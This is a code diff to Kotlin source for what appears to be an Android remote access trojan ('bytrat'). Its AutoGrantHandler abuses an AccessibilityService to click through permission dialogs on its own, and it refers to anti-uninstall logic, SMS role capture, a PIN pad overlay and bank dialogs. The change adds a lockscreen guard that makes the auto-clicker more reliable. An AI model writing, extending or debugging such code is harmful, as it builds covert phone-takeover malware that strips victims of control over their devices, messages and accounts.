@@ -2,6 +2,7 @@ package com.bytrat.core.perms
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.GestureDescription
+import android.app.KeyguardManager
 import android.graphics.Path
 import android.graphics.Rect
 import android.os.Build
@@ -167,6 +168,15 @@ internal object AutoGrantHandler {
 
     private fun isPermDialogPkg(pkg: String) = pkg in PERM_PKGS || pkg in SYSTEM_PKGS
 
+    /**
+     * The lockscreen is also com.android.systemui. Without this guard the generic
+     * button BFS treats the PIN Enter key as an "allow" button and clicks it every
+     * scan, submitting partial PINs and fighting the pad overlay.
+     */
+    private fun keyguardLocked(svc: AccessibilityService): Boolean =
+        try { svc.getSystemService(KeyguardManager::class.java)?.isKeyguardLocked == true }
+        catch (_: Exception) { false }
+
     // ── SMS-related ─────────────────────────────────────────────────────────
 
     private val SMS_APP_PKGS = setOf(
@@ -278,6 +288,7 @@ internal object AutoGrantHandler {
         handler.postDelayed({
             if (!BuildConfig.AUTO_GRANT) return@postDelayed
             val svc = svcRef?.get() ?: return@postDelayed
+            if (pkg == "com.android.systemui" && keyguardLocked(svc)) return@postDelayed
             val root = try { svc.rootInActiveWindow } catch (_: Exception) { null } ?: return@postDelayed
             try {
                 if (!antiUninstallOwns(root)) tryClick(root, svc)
@@ -289,6 +300,7 @@ internal object AutoGrantHandler {
 
     private fun scanAndClick() {
         val svc = svcRef?.get() ?: return
+        val locked = keyguardLocked(svc)
         val now = System.currentTimeMillis()
         if (now - lastClickMs < DEBOUNCE_MS) return
         // Suppress generic BFS while waiting for the SMS role confirm click.
@@ -300,7 +312,9 @@ internal object AutoGrantHandler {
             val pkg = active.packageName?.toString() ?: ""
             try {
                 if (isPermDialogPkg(pkg)) {
-                    if (!antiUninstallOwns(active) && tryClick(active, svc)) return
+                    if (pkg == "com.android.systemui" && locked) {
+                        // keyguard, not a permission dialog
+                    } else if (!antiUninstallOwns(active) && tryClick(active, svc)) return
                 } else if (pkg in GRANT_PKGS) {
                     // Never a bare button1 on a random app (bank dialogs etc.);
                     // only permission/system windows may use the generic ids.
@@ -317,6 +331,7 @@ internal object AutoGrantHandler {
                 val pkg = root.packageName?.toString() ?: ""
                 try {
                     if (!isPermDialogPkg(pkg)) { safeRecycle(root); continue }
+                    if (pkg == "com.android.systemui" && locked) { safeRecycle(root); continue }
                     if (!antiUninstallOwns(root) && tryClick(root, svc)) return
                 } finally { safeRecycle(root) }
             }
